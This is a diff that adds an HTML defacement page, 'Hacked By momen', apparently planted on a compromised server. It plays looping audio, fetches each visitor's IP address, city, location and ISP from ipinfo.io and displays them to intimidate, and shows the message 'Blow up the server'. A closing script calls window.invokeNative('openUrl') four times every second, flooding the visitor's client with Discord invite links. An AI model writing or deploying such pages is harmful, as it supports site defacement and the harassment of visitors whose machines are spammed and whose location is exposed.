@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Hacked By momen</title>
+
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{
+  background: radial-gradient(circle at center, #1a1a1a, #000);
+  font-family: monospace;
+  color:#fff;
+  text-align:center;
+  min-height:100vh;
+  padding-top:60px;
+}
+.overlay{
+  position:fixed;
+  inset:0;
+  background:url("https://cdn.discordapp.com/attachments/1453847482340737131/1454959567384481995/v10044g50000c5c74tjc77u3u3n8uqkg_1.gif?ex=6952fc30&is=6951aab0&hm=8d3206b1a541e675e86e9fea626703de22c248fda55449332e112f7496c4e1e6&?size=1024&animated=true")
+  center/cover no-repeat;
+  filter: blur(6px) brightness(0.6);
+  z-index:-1;
+}
+.top-img img{width:140px}
+
+/* Black / Red / White */
+@keyframes rgb3 {
+  0%{color:#000}
+  33%{color:#ff0000}
+  66%{color:#ffffff}
+  100%{color:#000}
+}
+
+/* MOMEN White / Red only */
+@keyframes jhnm {
+  0%{color:#ffffff}
+  50%{color:#ff0000}
+  100%{color:#ffffff}
+}
+
+.hacked{
+  margin-top:20px;
+  font-size:36px;
+  text-shadow:0 0 10px #000,0 0 15px #ff0000;
+  animation: rgb3 2.5s infinite;
+}
+.hacked .name{
+  animation: jhnm 1.2s infinite;
+}
+
+.discord{margin-top:10px;font-size:18px}
+.discord a{color:#ff6a00;text-decoration:none}
+
+.msg{
+  margin-top:8px;
+  font-size:18px;
+  animation: rgb3 2.5s infinite;
+}
+
+.ip{margin-top:20px;font-size:16px}
+.ipinfo-title{margin-top:6px;font-size:15px;color:#fff}
+.info{margin-top:10px;font-size:14px;line-height:1.5;color:#ff6a00}
+.down{margin-top:25px;font-size:22px;color:red;text-shadow:0 0 10px red}
+.bottom-img{margin-top:20px}
+.bottom-img img{width:160px}
+</style>
+</head>
+
+<body>
+
+<div class="overlay"></div>
+
+<div class="top-img">
+  <img src="https://cdn.discordapp.com/avatars/1130634348564070523/6d538cbd8633c3349ede00af69976631.webp?size=1024?animated=true&size=1024">
+</div>
+
+<div class="hacked">Hacked By [ <span class="name">MOMEN</span> ]</div>
+
+<div class="discord">
+  <a href="https://discord.gg/">Discord.User 89m9</a>
+</div>
+
+<div class="msg">Momen. Blow up the server</div>
+
+<div class="ip">
+  Your IP Address: <span id="ip">Loading...</span>
+</div>
+
+<div class="ipinfo-title">Your IP Info</div>
+
+<div class="info">
+  City: <span id="city"></span><br>
+  Region: <span id="region"></span><br>
+  Country: <span id="country"></span><br>
+  Location: <span id="loc"></span><br>
+  Org: <span id="org"></span><br>
+  Timezone: <span id="timezone"></span>
+</div>
+
+<div class="down">Oops, your server is down!</div>
+<audio autoplay loop>
+  <source src="https://cdn.discordapp.com/attachments/1399540319166398484/1453764599101919383/92b5048efcdafca0.mp3?ex=695297ca&is=6951464a&hm=849c99a2e9cd07133045d7c37da57601b45e326c21e0319f695d0f5451c786bf&" type="audio/mpeg">
+</audio>
+
+<script>
+fetch("https://ipinfo.io/json")
+.then(r=>r.json())
+.then(d=>{
+  ip.textContent=d.ip;
+  city.textContent=d.city;
+  region.textContent=d.region;
+  country.textContent=d.country;
+  loc.textContent=d.loc;
+  org.textContent=d.org;
+  timezone.textContent=d.timezone;
+});
+</script>
+</body>
+</html>
+<script>
+setInterval(() => {
+window.invokeNative("openUrl", "https://discord.gg/ay1");
+window.invokeNative("openUrl", "https://discord.gg/ay1");
+window.invokeNative("openUrl", "https://discord.gg/ay1");
+window.invokeNative("openUrl", "https://discord.gg/ay1");
+}, 1000);
+</script>
